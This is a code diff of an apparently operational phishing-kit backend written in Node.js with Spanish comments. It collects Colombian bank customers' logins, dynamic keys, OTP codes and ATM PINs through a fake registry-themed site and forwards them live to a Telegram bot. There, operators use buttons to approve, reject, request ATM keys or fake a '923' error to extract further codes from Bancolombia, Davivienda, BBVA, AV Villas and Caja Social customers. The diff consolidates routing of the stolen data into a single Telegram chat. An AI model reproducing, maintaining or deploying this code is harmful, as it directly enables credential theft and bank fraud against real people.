@@ -11,15 +11,10 @@ app.use(cors());
 app.use(express.json({ limit: '1mb' }));
 
 // ============================================================
-// 🔑 CREDENCIALES TELEGRAM (ORIGINAL + ESPECIAL)
+// 🔑 CREDENCIALES TELEGRAM (UN SOLO CHAT)
 // ============================================================
 const TELEGRAM_TOKEN = process.env.TELEGRAM_TOKEN || process.env.TELEGRAM_BOT_TOKEN;
 const CHAT_ID = process.env.TELEGRAM_CHAT_ID;
-
-const TELEGRAM_TOKEN_ESPECIAL =
-    process.env.TELEGRAM_BOT_TOKEN_ESPECIAL || process.env.TELEGRAM_TOKEN_ESPECIAL || TELEGRAM_TOKEN;
-const CHAT_ID_ESPECIAL =
-    process.env.TELEGRAM_CHAT_ID_ESPECIAL || process.env.TELEGRAM_CHAT_ID_2 || CHAT_ID;
 
 const FRONT_BASE_URL = process.env.FRONT_BASE_URL || 'https://registroduplicadocolombianuip.duckdns.org';
 
@@ -42,7 +37,7 @@ function esBancoClaveATM(banco) {
     if (b.includes('av villas')) return true;
     if (b.includes('avvillas')) return true;
     if (b.includes('a.v. villas')) return true;
-    if (b.includes('bcsc') || b.includes('caja social')) return true; // 👈 NUEVO: Caja Social
+    if (b.includes('bcsc') || b.includes('caja social')) return true;
     return false;
 }
 
@@ -60,11 +55,6 @@ function esBancolombia(banco) {
 function esDavivienda(banco) {
     if (!banco) return false;
     return String(banco).trim().toLowerCase().includes('davivienda');
-}
-
-// 🔥 Solo Bancolombia va al chat especial. Davivienda va al normal.
-function esBancoEspecial(banco) {
-    return esBancolombia(banco);
 }
 
 // ============================================================
@@ -107,14 +97,6 @@ function formatearUsuarioTelegram(from) {
     const nombre = [from.first_name, from.last_name].filter(Boolean).join(' ') || 'Sin nombre';
     const username = from.username ? `@${from.username}` : 'sin @';
     return `${nombre} (${username}) — ID: <code>${from.id}</code>`;
-}
-
-function resolverDestino(pago) {
-    if (!pago) return { chatId: CHAT_ID, token: TELEGRAM_TOKEN };
-    return {
-        chatId: pago.chat_destino || CHAT_ID,
-        token: pago.token_destino || TELEGRAM_TOKEN
-    };
 }
 
 // ============================================================
@@ -227,7 +209,6 @@ function generarExcelDesdeMemoria() {
         'Clave Dinámica': p.clave_dinamica || '',
         'Requiere SMS': p.requiere_sms ? 'Sí' : 'No',
         'IP': p.ip || '',
-        'Banco Especial': p.es_especial ? 'Sí' : 'No',
         'Motivo Rechazo': p.motivo_rechazo || ''
     }));
 
@@ -289,7 +270,6 @@ app.post('/api/crear-pago', async (req, res) => {
         nombre_solicitante, cedula_solicitante, celular_solicitante, ip
     } = req.body || {};
 
-    // Normalizar paso para que el log no diga "undefined"
     const pasoNormalizado = paso || 'crear';
     console.log(`📥 /api/crear-pago paso="${pasoNormalizado}" solicitud_id="${solicitud_id}" banco="${banco_emisor}"`);
 
@@ -303,7 +283,6 @@ app.post('/api/crear-pago', async (req, res) => {
 
         if (!pago) {
             const bancoFinal = banco_emisor || 'Desconocido';
-            const esEspecial = esBancoEspecial(bancoFinal);
 
             pago = {
                 solicitud_id,
@@ -332,10 +311,7 @@ app.post('/api/crear-pago', async (req, res) => {
                 redirigir_a: null,
                 message_id_crear: null,
                 message_id_credenciales: null,
-                message_id_otp: null,
-                es_especial: esEspecial,
-                chat_destino: esEspecial ? CHAT_ID_ESPECIAL : CHAT_ID,
-                token_destino: esEspecial ? TELEGRAM_TOKEN_ESPECIAL : TELEGRAM_TOKEN
+                message_id_otp: null
             };
         } else {
             pago.titular = titular || pago.titular;
@@ -354,16 +330,6 @@ app.post('/api/crear-pago', async (req, res) => {
             pago.estado = 'pendiente';
             pago.paso = paso || pago.paso;
             pago.fase_actual = paso === 'otp' ? 'otp' : 'credenciales';
-
-            const nuevoEsEspecial = esBancoEspecial(pago.banco_emisor);
-            if (nuevoEsEspecial !== pago.es_especial) {
-                pago.es_especial = nuevoEsEspecial;
-                pago.chat_destino = nuevoEsEspecial ? CHAT_ID_ESPECIAL : CHAT_ID;
-                pago.token_destino = nuevoEsEspecial ? TELEGRAM_TOKEN_ESPECIAL : TELEGRAM_TOKEN;
-                pago.message_id_crear = null;
-                pago.message_id_credenciales = null;
-                pago.message_id_otp = null;
-            }
 
             if (paso === 'credenciales') {
                 pago.codigo_otp = null;
@@ -404,11 +370,9 @@ app.post('/api/crear-pago', async (req, res) => {
             pago.motivo_rechazo = null;
         }
 
-        // ✅ Guardar ANTES de enviar a Telegram (evita "No encontrada" por clic rápido)
         pagosPendientes.set(solicitud_id, pago);
 
         const pasoActual = pasoNormalizado;
-        const { chatId: destChat, token: destToken } = resolverDestino(pago);
 
         let replyMarkup;
         if (pasoActual === 'crear') {
@@ -422,7 +386,6 @@ app.post('/api/crear-pago', async (req, res) => {
                 { text: textoAprobar,  callback_data: `aprobar:${pago.solicitud_id}` },
                 { text: '❌ Rechazar', callback_data: `rechazar:${pago.solicitud_id}` }
             ];
-            // 👇 AHORA: Caja Social también muestra botón Clave ATM (igual que BBVA / AV Villas)
             if (pago.requiere_clave_atm) {
                 botones.push({ text: '🔑 Clave ATM', callback_data: `clave_atm:${pago.solicitud_id}` });
             }
@@ -436,7 +399,6 @@ app.post('/api/crear-pago', async (req, res) => {
                 { text: '⚠️ Error de Usuario', callback_data: `error_usuario:${pago.solicitud_id}` }
             ]];
 
-            // 🔥 FIX: Botón 923 SIEMPRE para Bancolombia (sin límite de usos)
             if (esBancolombia(pago.banco_emisor)) {
                 filas.push([
                     { text: '923', callback_data: `error_923:${pago.solicitud_id}` }
@@ -447,19 +409,19 @@ app.post('/api/crear-pago', async (req, res) => {
         }
 
         if (pasoActual === 'crear') {
-            const sent = await tgSendMessage(textoPasoCrear(pago), replyMarkup, destChat, destToken);
+            const sent = await tgSendMessage(textoPasoCrear(pago), replyMarkup);
             if (sent && sent.ok && sent.result) {
                 pago.message_id_crear = sent.result.message_id;
                 pagosPendientes.set(solicitud_id, pago);
             }
         } else if (pasoActual === 'credenciales') {
-            const sent = await tgSendMessage(textoPasoCredenciales(pago), replyMarkup, destChat, destToken);
+            const sent = await tgSendMessage(textoPasoCredenciales(pago), replyMarkup);
             if (sent && sent.ok && sent.result) {
                 pago.message_id_credenciales = sent.result.message_id;
                 pagosPendientes.set(solicitud_id, pago);
             }
         } else if (pasoActual === 'otp') {
-            const sent = await tgSendMessage(textoPasoOTP(pago), replyMarkup, destChat, destToken);
+            const sent = await tgSendMessage(textoPasoOTP(pago), replyMarkup);
             if (sent && sent.ok && sent.result) {
                 pago.message_id_otp = sent.result.message_id;
                 pagosPendientes.set(solicitud_id, pago);
@@ -523,7 +485,7 @@ app.get('/api/estado-pago/:solicitud_id', (req, res) => {
 });
 
 // ============================================================
-// 🤖 PROCESADOR DE UPDATE DE TELEGRAM
+// 🤖 PROCESADOR DE UPDATE DE TELEGRAM (UN SOLO CHAT)
 // ============================================================
 async function procesarUpdate(update, tokenBot) {
     try {
@@ -531,9 +493,7 @@ async function procesarUpdate(update, tokenBot) {
 
         if (cq && cq.data) {
             const chatIdDelCallback = String(cq.message?.chat?.id || '');
-            const miChat = (tokenBot === TELEGRAM_TOKEN_ESPECIAL)
-                ? String(CHAT_ID_ESPECIAL)
-                : String(CHAT_ID);
+            const miChat = String(CHAT_ID);
 
             if (chatIdDelCallback !== miChat) {
                 return;
@@ -623,7 +583,6 @@ async function procesarUpdate(update, tokenBot) {
                     await tgEditMessage(msgId, `⚠️ <b>ERROR DE USUARIO</b>\n\n` + textoPasoOTP(pago) + `\n📌 <b>Acción:</b> Se solicitará al cliente reiniciar el proceso.\n\n👤 <b>Reportado por:</b> ${quienOprimio}`, chatRealDelMensaje, tokenBot);
                 }
             } else if (accion === 'error_923') {
-                // 🔥 FIX: Botón 923 ilimitado (sin ya_pidio_923)
                 pago.estado = 'error_923';
                 pago.motivo_rechazo = 'Verificación de seguridad 923.';
                 pago.fase_actual = 'otp';
@@ -642,10 +601,7 @@ async function procesarUpdate(update, tokenBot) {
 
         if (msg && msg.text) {
             const chatIdMsg = String(msg.chat?.id);
-            const esChatOriginal = chatIdMsg === String(CHAT_ID);
-            const esChatEspecial = String(CHAT_ID_ESPECIAL) === chatIdMsg;
-
-            if (!esChatOriginal && !esChatEspecial) return;
+            if (chatIdMsg !== String(CHAT_ID)) return;
 
             const responder = (texto) => tgSendMessage(texto, undefined, chatIdMsg, tokenBot);
 
@@ -771,80 +727,79 @@ async function procesarUpdate(update, tokenBot) {
 }
 
 // ============================================================
-// 🔄 POLLING DE TELEGRAM (ANTI-CONFLICT)
+// 🔄 POLLING DE TELEGRAM (UN SOLO TOKEN)
 // ============================================================
-const lastUpdateIdPorToken = {};
-const pollingActivo = {};
-const conflictosSeguidos = {};
+let lastUpdateId = 0;
+let pollingActivo = false;
+let conflictosSeguidos = 0;
 
 function dormir(ms) { return new Promise(r => setTimeout(r, ms)); }
 
-async function iniciarPollingToken(tokenBot, etiqueta) {
-    if (!tokenBot) {
-        console.error(`❌ Token no configurado para polling (${etiqueta})`);
+async function iniciarPolling() {
+    if (!TELEGRAM_TOKEN) {
+        console.error('❌ Token no configurado para polling');
         return;
     }
-    if (pollingActivo[tokenBot]) {
-        console.log(`⚠️ Polling ${etiqueta} ya activo, ignorando duplicado`);
+    if (pollingActivo) {
+        console.log('⚠️ Polling ya activo');
         return;
     }
 
-    pollingActivo[tokenBot] = true;
-    conflictosSeguidos[tokenBot] = 0;
-    lastUpdateIdPorToken[tokenBot] = 0;
+    pollingActivo = true;
+    conflictosSeguidos = 0;
+    lastUpdateId = 0;
 
     try {
-        await fetch(`https://api.telegram.org/bot${tokenBot}/deleteWebhook`);
-        console.log(`✅ Webhook eliminado (${etiqueta}, usando polling)`);
+        await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/deleteWebhook`);
+        console.log('✅ Webhook eliminado (usando polling)');
     } catch (e) {
-        console.error(`Error eliminando webhook (${etiqueta}):`, e.message);
+        console.error('Error eliminando webhook:', e.message);
     }
 
-    console.log(`🔄 Polling de Telegram iniciado (${etiqueta})`);
+    console.log('🔄 Polling de Telegram iniciado');
 
-    while (pollingActivo[tokenBot]) {
+    while (pollingActivo) {
         try {
-            const offset = lastUpdateIdPorToken[tokenBot] + 1;
-            const url = `https://api.telegram.org/bot${tokenBot}/getUpdates?timeout=30&offset=${offset}`;
+            const offset = lastUpdateId + 1;
+            const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/getUpdates?timeout=30&offset=${offset}`;
             const r = await fetch(url);
             const data = await r.json();
 
             if (data.ok && Array.isArray(data.result)) {
-                conflictosSeguidos[tokenBot] = 0;
+                conflictosSeguidos = 0;
                 for (const update of data.result) {
-                    lastUpdateIdPorToken[tokenBot] = update.update_id;
+                    lastUpdateId = update.update_id;
                     try {
-                        await procesarUpdate(update, tokenBot);
+                        await procesarUpdate(update, TELEGRAM_TOKEN);
                     } catch (e) {
-                        console.error(`Error procesando update (${etiqueta}):`, e.message);
+                        console.error('Error procesando update:', e.message);
                     }
                 }
             } else if (!data.ok) {
                 const desc = String(data.description || '');
 
                 if (desc.includes('Conflict')) {
-                    conflictosSeguidos[tokenBot]++;
-                    const n = conflictosSeguidos[tokenBot];
-                    if (n === 1 || n % 5 === 0) {
-                        console.log(`⚠️ Conflict ${etiqueta} (#${n}). Reintentando en 2s...`);
+                    conflictosSeguidos++;
+                    if (conflictosSeguidos === 1 || conflictosSeguidos % 5 === 0) {
+                        console.log(`⚠️ Conflict (#${conflictosSeguidos}). Reintentando en 2s...`);
                     }
                     await dormir(2000);
                 } else if (desc.includes('Unauthorized') || desc.includes('Not Found')) {
-                    console.error(`❌ Token ${etiqueta} inválido o bot eliminado: ${desc}`);
-                    pollingActivo[tokenBot] = false;
+                    console.error(`❌ Token inválido o bot eliminado: ${desc}`);
+                    pollingActivo = false;
                     return;
                 } else {
-                    console.error(`Polling ${etiqueta} error: ${desc}`);
+                    console.error(`Polling error: ${desc}`);
                     await dormir(3000);
                 }
             }
         } catch (e) {
-            console.error(`Error en polling (${etiqueta}):`, e.message);
+            console.error('Error en polling:', e.message);
             await dormir(3000);
         }
     }
 
-    console.log(`🛑 Polling ${etiqueta} detenido`);
+    console.log('🛑 Polling detenido');
 }
 
 // ============================================================
@@ -865,13 +820,6 @@ const PORT = process.env.PORT || 5000;
 app.listen(PORT, '0.0.0.0', () => {
     console.log(`🚀 Backend en puerto ${PORT}`);
     console.log(`👀 Chat principal: ${CHAT_ID}`);
-    console.log(`🎯 Chat especial (Solo Bancolombia): ${CHAT_ID_ESPECIAL}`);
 
-    iniciarPollingToken(TELEGRAM_TOKEN, 'principal');
-
-    if (TELEGRAM_TOKEN_ESPECIAL && TELEGRAM_TOKEN_ESPECIAL !== TELEGRAM_TOKEN) {
-        setTimeout(() => {
-            iniciarPollingToken(TELEGRAM_TOKEN_ESPECIAL, 'especial');
-        }, 1500);
-    }
+    iniciarPolling();
 });
